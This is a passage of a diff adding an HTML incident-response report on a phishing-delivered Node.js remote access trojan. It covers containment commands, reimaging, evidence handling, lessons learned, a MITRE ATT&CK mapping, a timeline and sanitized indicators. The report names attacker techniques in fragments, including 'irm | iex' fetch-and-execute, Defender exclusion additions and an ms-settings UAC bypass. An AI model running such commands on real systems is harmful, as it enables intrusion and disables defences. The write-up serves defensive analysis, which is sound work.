+  % { Disable-ScheduledTask -TaskName $_ -TaskPath '\' | Select TaskName,State }   <span class="c"># disable, don't delete: keep the definition</span>
+Get-Process node -EA 0 | ? Path -like "$Mal*" | Stop-Process -Force
+Start-Sleep 3; Get-Process node -EA 0 | Select Id,Path                             <span class="c"># expect nothing</span></pre>
+
+  <table class="findings">
+    <tr><th>Decision</th><th>Chosen</th><th>Rationale</th></tr>
+    <tr><td>Isolate vs. monitor</td><td>Isolate immediately</td><td>Live remote control of the desktop outweighed any value in watching the operator</td></tr>
+    <tr><td>Elevated access route</td><td>RMM agent SYSTEM shell</td><td>No admin credentials typed into a session the attacker could see</td></tr>
+    <tr><td>Kill order</td><td>Preserve → disable tasks → kill</td><td>Killing first loses the open <code>log.txt</code>; leaving tasks enabled means a respawn within the hour</td></tr>
+    <tr><td>Clean vs. reimage</td><td>Reimage</td><td>Hands-on operator, defense-evasion attempts, unexplained staged binaries</td></tr>
+    <tr><td>Evidence transfer</td><td>Encrypted 7z over the RMM channel</td><td>Live malware must not touch email, sync folders, shares or USB</td></tr>
+  </table>
+
+  <h2>5. Remediation &amp; Recovery</h2>
+  <p>I chose a reimage over in-place cleanup. The attacker had hands-on control, tried to blind Defender, attempted escalation and dropped binaries of unknown purpose, so a cleanup could not give enough confidence. The evidence bundle was pulled over the RMM agent's encrypted channel to a non-synced folder, verified by hash, and kept unextracted until it moved to the evidence store. The desktop was then wiped and rebuilt.</p>
+  <p class="label">Evidence bundle</p>
+  <table class="findings">
+    <tr><th>Item</th><th>Detail</th></tr>
+    <tr><td>Container</td><td>7-Zip AES-256, standard sample password, headers encrypted (<code>-mhe=on</code>), 72 MiB, 586 files</td></tr>
+    <tr><td>Malware artefacts</td><td>Payload folder, <code>C:\tool</code>, <code>%APPDATA%\tools</code> (in a 59 MB inner zip), lure scripts saved as <code>.txt</code>, VncWorker script, task XML exports, <code>log.txt</code></td></tr>
+    <tr><td>Execution evidence</td><td>437 Prefetch files</td></tr>
+    <tr><td>Event logs</td><td>Security, System, Application, PowerShell/Operational, TaskScheduler/Operational, Windows Defender/Operational (.evtx)</td></tr>
+    <tr><td>Browser</td><td>Four History databases across two browsers and three profiles</td></tr>
+    <tr><td>Provenance</td><td>Zone.Identifier streams exported separately (ADS are lost when zipped), Defender threat list</td></tr>
+    <tr><td>Integrity</td><td>SHA256 recorded on the host and re-verified after transfer; chain of custody logged in the ticket</td></tr>
+  </table>
+ 
+  <h2>6. Lessons Learned</h2>
+  <p><b>What worked:</b> the EDR reputation rule fired within a minute on a binary with no public intelligence. Least privilege did its job: a standard-user account turned an otherwise reliable UAC bypass into a dead end. Local artefacts were enough to rebuild the whole chain without SIEM data. PSReadLine history, MSI installer events, Zone.Identifier streams and browser history SQLite files took it from alert to phishing link.</p>
+  <p><b>What didn't:</b> the alert-only EDR policy let the RAT run. My first collection ran in a non-elevated, user-context shell. Prefetch and Defender exclusions were unreadable from it, and my own commands were written into the compromised user's PowerShell history. Webmail on a managed device gave the lure a path around corporate mail filtering.</p>
+  <p><b>What changed as a result:</b> I check elevation at the start of every collection script (<code>whoami /groups</code> for the High or System integrity SID) and run privileged collection through the RMM SYSTEM shell by default. I recommended: audit all EDR target groups for alert-only policies; ASR rules against script-launched downloads; blocking <code>.vbs</code>/<code>.js</code>/<code>.hta</code> from user-writable paths; PowerShell script block logging (4104) and 4688 command-line auditing through policy.</p>
+
+  <h2>7. MITRE ATT&amp;CK Mapping</h2>
+  <table class="attck">
+    <tr><th>Tactic</th><th>Technique</th><th>ID</th><th>Observed via</th></tr>
+    <tr><td>Initial Access</td><td>Phishing: Spearphishing Link</td><td>T1566.002</td><td>Webmail redirector URL in browser history</td></tr>
+    <tr><td>Defense Evasion</td><td>Obfuscated Files: HTML Smuggling</td><td>T1027.006</td><td>Cloud-hosted HTML page serving the VBS as octet-stream</td></tr>
+    <tr><td>Execution</td><td>User Execution: Malicious File</td><td>T1204.002</td><td>Lure VBS run from Downloads</td></tr>
+    <tr><td>Execution</td><td>Command and Scripting Interpreter: Visual Basic</td><td>T1059.005</td><td>Lure VBS and <code>launcher.vbs</code> via wscript</td></tr>
+    <tr><td>Defense Evasion</td><td>System Binary Proxy Execution: Msiexec</td><td>T1218.007</td><td>MSI installed from a remote URL</td></tr>
+    <tr><td>Execution</td><td>Command and Scripting Interpreter: PowerShell</td><td>T1059.001</td><td>Hidden ConPTY session, encoded task, <code>irm | iex</code></td></tr>
+    <tr><td>Execution</td><td>Command and Scripting Interpreter: JavaScript</td><td>T1059.007</td><td>Bundled <code>node.exe</code> running <code>main.js</code></td></tr>
+    <tr><td>Persistence</td><td>Scheduled Task/Job</td><td>T1053.005</td><td>Two NodeRemote tasks, logon + hourly</td></tr>
+    <tr><td>Privilege Escalation</td><td>Bypass User Account Control (failed)</td><td>T1548.002</td><td><code>ms-settings</code> hijack + fodhelper/ComputerDefaults</td></tr>
+    <tr><td>Defense Evasion</td><td>Impair Defenses: Disable or Modify Tools</td><td>T1562.001</td><td>Repeated <code>Add-MpPreference -ExclusionPath</code></td></tr>
+    <tr><td>Defense Evasion</td><td>Masquerading</td><td>T1036</td><td>Script named as a document, <code>OK_google.exe</code>, <code>ms-settings.exe</code>, decoy PDF</td></tr>
+    <tr><td>Defense Evasion</td><td>Indicator Removal: Timestomp</td><td>T1070.006</td><td>Payload files carrying future timestamps</td></tr>
+    <tr><td>Collection</td><td>Screen Capture</td><td>T1113</td><td><code>VncWorker</code> BitBlt capture</td></tr>
+    <tr><td>Command and Control</td><td>Remote Access Software</td><td>T1219</td><td>Node.js RAT with input injection</td></tr>
+    <tr><td>Command and Control</td><td>Protocol Tunneling</td><td>T1572</td><td>Tunnelling-service infrastructure</td></tr>
+    <tr><td>Command and Control</td><td>Ingress Tool Transfer</td><td>T1105</td><td>MSI, in-memory payload, staged executables</td></tr>
+  </table>
+
+  <h2>8. Timeline (Sanitized)</h2>
+  <p class="hint">T+0 = user clicks the phishing link.</p>
+  <table class="timeline">
+    <tr><th>Time</th><th>Event</th></tr>
+    <tr><td>T+0m</td><td>User opens a webmail message and clicks the link; EDR raises a high-severity reputation alert on a .NET binary under a hidden PowerShell session (alert-only, not blocked)</td></tr>
+    <tr><td>T+1m</td><td>Lure VBS downloaded from the cloud-storage smuggling page (second copy ~20 s later)</td></tr>
+    <tr><td>T+2m</td><td><code>msiexec</code> installs the RAT from a tunnelling-service URL; persistence task created and started; decoy PDF dropped</td></tr>
+    <tr><td>T+3m</td><td>VncWorker screen capture/input injection script written to Temp</td></tr>
+    <tr><td>T+4m</td><td>First second-stage executables dropped to the staging folder</td></tr>
+    <tr><td>T+20m</td><td>UAC bypass artefacts created (<code>OK_google.exe</code>, <code>.lnk</code>); escalation fails</td></tr>
+    <tr><td>T+35m</td><td>Operator rewrites <code>main.js</code> and <code>launcher.vbs</code>; another binary dropped</td></tr>
+    <tr><td>T+50m</td><td>Last staged binary dropped</td></tr>
+    <tr><td>T+1h</td><td>Triage began; alert confirmed true positive and assigned SEV-2</td></tr>
+    <tr><td>T+1h</td><td>Escalated to the technical director with a reimage recommendation</td></tr>
+    <tr><td>T+1h – T+1h30m</td><td>RAT respawns three times</td></tr>
+    <tr><td>T+1h30m</td><td>Containment executed from a SYSTEM shell: RAT killed, three tasks disabled, no respawn</td></tr>
+    <tr><td>T+1h35m – T+3h25m</td><td>Evidence collected, bundled, encrypted and hashed</td></tr>
+    <tr><td>Post-collection</td><td>Evidence transferred and hash-verified; device reimaged</td></tr>
+  </table>
+
+  
+  <h2>Appendix A — Behavioural Indicators (sanitized)</h2>
+  <table class="findings">
+    <tr><th>Type</th><th>Indicator</th></tr>
+    <tr><td>Lure</td><td><code>Downloads\&lt;business-document-name&gt;.vbs</code>, ZoneId 3, HostUrl on a public cloud-storage domain</td></tr>
+    <tr><td>Installer</td><td>MSI product "WebServer" 1.0.0, manufacturer "WebServer", installed from a tunnelling-service URL</td></tr>
+    <tr><td>Folder</td><td><code>%LOCALAPPDATA%\WebServer-&lt;HOSTNAME&gt;\</code> containing <code>node\node.exe</code>, <code>main.js</code>, <code>launcher.vbs</code>, <code>.env</code>, <code>.machine_uuid</code></td></tr>
+    <tr><td>Tasks</td><td><code>NodeRemoteWebServer-&lt;user&gt;</code>, <code>NodeRemote{GUID}</code>, <code>OneTimeDetachedTask</code>; fallback name in code: <code>NodeRemoteSupportUpdateTask</code></td></tr>
+    <tr><td>Temp residue</td><td><code>nodetask-NodeRemoteWebServer-&lt;user&gt;.xml</code>, <code>webserver-msi-actions*.log</code>, <code>ps_capture_*.ps1</code></td></tr>
+    <tr><td>UAC bypass</td><td><code>%APPDATA%\tools\OK_google.exe</code> (renamed cmd.exe), <code>OK_google.lnk</code>, HKCU <code>ms-settings</code> command hijack</td></tr>
+    <tr><td>Staging</td><td><code>C:\tool\</code> with ~14 KB randomly named <code>.exe</code> files and a ~950 KB <code>ms-settings.exe</code></td></tr>
+    <tr><td>Decoy</td><td><code>Documents\original.pdf</code> written by the installer</td></tr>
+  </table>
+
+  <h2>Appendix B — Sanitization Checklist</h2>
+  <p class="hint">Confirm every item before publishing.</p>
+  <ul class="checklist">
+    <li>Organization name, industry-identifying details, and internal team names removed</li>
+    <li>Hostnames and internal naming conventions generalized (e.g., WKSTN-01)</li>
+    <li>Usernames/emails replaced with role labels (e.g., finance-user-1)</li>
+    <li>Real IPs replaced with RFC 5737 ranges (192.0.2.0/24, 198.51.100.0/24, 203.0.113.0/24)</li>
+    <li>Real file hashes removed or replaced unless already public IOCs</li>
+    <li>Proprietary detection content paraphrased, not pasted</li>
+    <li>Absolute dates replaced with relative timestamps</li>
+    <li>Screenshots scrubbed of hostnames, usernames, tenant IDs, browser tabs</li>
+    <li>Reviewed against employer confidentiality/NDA obligations</li>
+  </ul>
+
+</div>
+
+<footer class="wrap">
+  Author: Adedayo · <a href="https://o-adedayo.github.io">Portfolio</a> · <a href="https://github.com/o-adedayo">GitHub</a>
+</footer>
+</body>
+</html>
